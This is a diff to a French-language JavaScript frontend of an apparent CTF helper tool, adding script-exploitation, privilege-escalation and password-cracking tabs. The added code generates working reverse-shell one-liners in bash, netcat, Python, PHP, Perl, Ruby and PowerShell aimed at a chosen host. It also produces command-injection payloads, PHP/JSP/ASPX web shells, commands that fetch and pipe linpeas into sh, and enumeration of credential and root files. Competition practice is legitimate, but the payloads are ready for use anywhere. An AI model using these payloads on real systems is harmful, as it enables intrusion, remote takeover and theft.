@@ -175,6 +175,8 @@ function renderChallenge(detail) {
     fillFileSelect("#poly-payload", []);
     fillFileSelect("#forensics-file", []);
     fillFileSelect("#network-file", []);
+    fillFileSelect("#crack-zip-file", []);
+    fillWordlistSelect([]);
     fillFileSelect("#rev-file", []);
     fillFileSelect("#osint-file", []);
     $("#diff-a").innerHTML = ""; $("#diff-b").innerHTML = "";
@@ -194,6 +196,8 @@ function renderChallenge(detail) {
   fillFileSelect("#poly-payload", detail.files);
   fillFileSelect("#forensics-file", detail.files);
   fillFileSelect("#network-file", detail.files);
+  fillFileSelect("#crack-zip-file", detail.files);
+  fillWordlistSelect(detail.files);
   fillFileSelect("#rev-file", detail.files);
   fillFileSelect("#osint-file", detail.files);
   fillDiffSelects();
@@ -209,6 +213,14 @@ function fillFileSelect(sel, files) {
   const el = $(sel);
   if (!files || !files.length) { el.innerHTML = `<option value="">(aucun fichier)</option>`; return; }
   el.innerHTML = files.map(f => `<option value="${f.path}">${f.path}</option>`).join("");
+}
+// La wordlist du cracking ZIP garde l'option « liste intégrée seule » en tête.
+function fillWordlistSelect(files) {
+  const el = $("#crack-zip-wl");
+  if (!el) return;
+  const opts = [`<option value="">liste intégrée seule</option>`]
+    .concat((files || []).map(f => `<option value="${f.path}">${f.path}</option>`));
+  el.innerHTML = opts.join("");
 }
 
 // ── Terminal / éditeur ───────────────────────────────────────────────
@@ -290,17 +302,32 @@ function baseName(filename) {
 }
 
 const OB_CATEGORIES = [
-  { key: "stego", label: "Stegano", sub: "image, audio ou fichier qui cache quelque chose" },
-  { key: "forensics", label: "Forensics", sub: "image disque, dump mémoire, carving" },
+  { key: "appscript", label: "App - Script", sub: "script vulnérable : injection de commande, reverse shell" },
+  { key: "appsysteme", label: "App - Système", sub: "accès à une machine : élévation de privilèges" },
+  { key: "cracking", label: "Cracking", sub: "casser un mot de passe : hash, archive ZIP" },
+  { key: "stego", label: "Stéganographie", sub: "image, audio ou fichier qui cache quelque chose" },
+  { key: "forensics", label: "Forensic", sub: "image disque, dump mémoire, carving" },
   { key: "reseau", label: "Réseau", sub: "capture pcap : flux TCP, identifiants, protocoles" },
-  { key: "crypto", label: "Crypto", sub: "texte chiffré, hash, RSA, XOR" },
+  { key: "crypto", label: "Cryptanalyse", sub: "texte chiffré, hash, RSA, XOR" },
   { key: "web", label: "Web", sub: "site à attaquer : formulaires, paramètres, cookies" },
-  { key: "pwn", label: "Pwn / Prog", sub: "service distant ou binaire à exploiter" },
+  { key: "pwn", label: "Programmation", sub: "le serveur pose des questions, on répond avec des blocs" },
   { key: "rev", label: "Reverse", sub: "binaire à comprendre et casser" },
   { key: "osint", label: "OSINT", sub: "retrouver une info à partir d'indices publics" },
   { key: "misc", label: "Autre", sub: "rien de tout ça, ou pas encore clair" },
 ];
-const TAB_BY_CATEGORY = { stego: "stego", stegano: "stego", forensics: "forensics", reseau: "network", network: "network", "réseau": "network", crypto: "crypto", web: "web", pwn: "pwn", prog: "pwn", rev: "rev", reverse: "rev", osint: "osint" };
+const TAB_BY_CATEGORY = {
+  appscript: "appscript", "app-script": "appscript", "app - script": "appscript",
+  appsysteme: "appsysteme", "app-systeme": "appsysteme", "app - système": "appsysteme", "app-système": "appsysteme",
+  cracking: "cracking",
+  stego: "stego", stegano: "stego", "stéganographie": "stego", steganographie: "stego",
+  forensics: "forensics", forensic: "forensics",
+  reseau: "network", network: "network", "réseau": "network",
+  crypto: "crypto", cryptanalyse: "crypto",
+  web: "web",
+  pwn: "pwn", prog: "pwn", programmation: "pwn",
+  rev: "rev", reverse: "rev",
+  osint: "osint",
+};
 
 function switchTab(tabName) {
   const btn = $(`.tab[data-tab="${tabName}"]`);
@@ -1594,6 +1621,108 @@ $("#network-stream-list").addEventListener("click", (ev) => {
   const btn = ev.target.closest("button[data-stream-index]");
   if (!btn) return;
   followNetworkStream($("#network-file").value, +btn.dataset.streamIndex);
+});
+
+// ── APP - SCRIPT (générateurs locaux, aucun appel serveur) ─────────────
+function revShells(h, p) {
+  return {
+    bash: `bash -i >& /dev/tcp/${h}/${p} 0>&1`,
+    sh: `sh -i >& /dev/tcp/${h}/${p} 0>&1`,
+    nc: `nc ${h} ${p} -e /bin/sh`,
+    "nc-mkfifo": `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ${h} ${p} >/tmp/f`,
+    python3: `python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("${h}",${p}));[os.dup2(s.fileno(),f) for f in(0,1,2)];pty.spawn("/bin/sh")'`,
+    php: `php -r '$s=fsockopen("${h}",${p});exec("/bin/sh -i <&3 >&3 2>&3");'`,
+    perl: `perl -e 'use Socket;$i="${h}";$p=${p};socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'`,
+    ruby: `ruby -rsocket -e'f=TCPSocket.open("${h}",${p}).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'`,
+    powershell: `powershell -nop -c "$c=New-Object System.Net.Sockets.TCPClient('${h}',${p});$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=([text.encoding]::ASCII).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$sb=([text.encoding]::ASCII).GetBytes($r+'> ');$s.Write($sb,0,$sb.Length);$s.Flush()}"`,
+  };
+}
+const TTY_CHEAT = [
+  "python3 -c 'import pty;pty.spawn(\"/bin/bash\")'",
+  "# puis Ctrl-Z, puis sur ton poste :",
+  "stty raw -echo; fg",
+  "# (Entrée Entrée) puis :",
+  "export TERM=xterm; export SHELL=/bin/bash",
+  "# sans python :",
+  "script -qc /bin/bash /dev/null",
+].join("\n");
+$("#btn-as-revshell")?.addEventListener("click", () => {
+  const h = $("#as-lhost").value.trim() || "LHOST", p = $("#as-lport").value.trim() || "4444";
+  $("#as-revshell-out").textContent = revShells(h, p)[$("#as-shell").value] + `\n\n# écoute de ton côté :\nnc -lvnp ${p}`;
+});
+$("#btn-as-cmdi")?.addEventListener("click", () => {
+  const c = $("#as-cmd").value.trim() || "id";
+  $("#as-cmdi-out").textContent = [
+    `; ${c}`, `| ${c}`, `|| ${c}`, `& ${c}`, `&& ${c}`, `$(${c})`, "`" + c + "`",
+    `%0a${c}`, `%0d%0a${c}`, `' ; ${c} ; '`, `" ; ${c} ; "`, `; ${c} #`,
+    `# test aveugle (temps) :`, `| sleep 5`, `$(sleep 5)`,
+  ].join("\n");
+});
+function webShell(kind, param) {
+  if (kind === "jsp") return `<%@ page import="java.util.*,java.io.*"%><% if(request.getParameter("${param}")!=null){Process p=Runtime.getRuntime().exec(request.getParameter("${param}"));BufferedReader d=new BufferedReader(new InputStreamReader(p.getInputStream()));String l;while((l=d.readLine())!=null){out.println(l);}}%>`;
+  if (kind === "aspx") return `<%@ Page Language="C#"%><%System.Diagnostics.Process p=new System.Diagnostics.Process();p.StartInfo.FileName="cmd.exe";p.StartInfo.Arguments="/c "+Request["${param}"];p.StartInfo.RedirectStandardOutput=true;p.StartInfo.UseShellExecute=false;p.Start();Response.Write(p.StandardOutput.ReadToEnd());%>`;
+  return `<?php system($_REQUEST["${param}"]); ?>`;
+}
+$("#btn-as-webshell")?.addEventListener("click", () => {
+  $("#as-webshell-out").textContent = webShell($("#as-webshell").value, $("#as-ws-param").value.trim() || "cmd")
+    + `\n\n# appel : ?${$("#as-ws-param").value.trim() || "cmd"}=id`;
+});
+if ($("#as-tty")) $("#as-tty").textContent = TTY_CHEAT;
+
+// ── APP - SYSTÈME (post-exploitation / privesc, commandes à copier) ────
+function sysCmds(kind, lhost) {
+  if (kind === "suid") return [
+    "# binaires SUID :", "find / -perm -4000 -type f 2>/dev/null",
+    "# SGID :", "find / -perm -2000 -type f 2>/dev/null",
+    "# capabilities :", "getcap -r / 2>/dev/null",
+    "# -> cherche chaque binaire sur https://gtfobins.github.io/",
+  ].join("\n");
+  if (kind === "download") {
+    const t = lhost || "10.0.0.1:8000", port = (t.split(":")[1] || "8000");
+    return [
+      `# sur ton poste, dans le dossier des outils :`, `python3 -m http.server ${port}`, "",
+      `curl http://${t}/linpeas.sh | sh`,
+      `wget http://${t}/linpeas.sh -O /tmp/lp.sh && chmod +x /tmp/lp.sh && /tmp/lp.sh`,
+      `wget http://${t}/pspy64 -O /tmp/pspy && chmod +x /tmp/pspy && /tmp/pspy`,
+    ].join("\n");
+  }
+  if (kind === "spawn") return TTY_CHEAT;
+  return [
+    "id; sudo -l", "uname -a; cat /etc/os-release",
+    "find / -perm -4000 -type f 2>/dev/null", "getcap -r / 2>/dev/null",
+    "cat /etc/crontab; ls -la /etc/cron.*",
+    "find / -writable -type d 2>/dev/null | grep -v '^/proc'",
+    "ls -la /home/*; cat ~/.bash_history 2>/dev/null",
+    "ps aux --forest | head -40", "ss -tulpn 2>/dev/null || netstat -tulpn",
+    "cat /etc/passwd; ls -la /root 2>/dev/null",
+  ].join("\n");
+}
+$("#view-appsysteme")?.addEventListener("click", (ev) => {
+  const btn = ev.target.closest("button.tile[data-sys]");
+  if (!btn) return;
+  $("#sys-out").textContent = sysCmds(btn.dataset.sys, $("#sys-lhost").value.trim());
+});
+
+// ── CRACKING ───────────────────────────────────────────────────────────
+$("#btn-crack-hashid")?.addEventListener("click", async () => {
+  const out = $("#crack-hash-out"); out.textContent = "…";
+  try { out.textContent = formatResult(await API.post("/api/crypto/hashid", { text: $("#crack-hash").value })); }
+  catch (e) { out.textContent = "Erreur: " + e.message; }
+});
+$("#btn-crack-hashcrack")?.addEventListener("click", async () => {
+  const out = $("#crack-hash-out"); out.textContent = "…";
+  try { out.textContent = formatResult(await API.post("/api/crypto/crack", { hash_value: $("#crack-hash").value })); }
+  catch (e) { out.textContent = "Erreur: " + e.message; }
+});
+$("#btn-crack-zip")?.addEventListener("click", async () => {
+  if (!requireChallenge()) return;
+  const relpath = $("#crack-zip-file").value;
+  if (!relpath) { alert("Choisis un fichier ZIP."); return; }
+  const out = $("#crack-zip-out"); out.textContent = "…";
+  const q = { relpath };
+  const wl = $("#crack-zip-wl").value; if (wl) q.wordlist = wl;
+  try { out.textContent = formatResult(await API.post(`/api/cracking/${enc(state.ctf)}/${enc(state.cat)}/${enc(state.chall)}/zip-crack`, null, q)); }
+  catch (e) { out.textContent = "Erreur: " + e.message; }
 });
 
 // ── CRYPTO ───────────────────────────────────────────────────────────
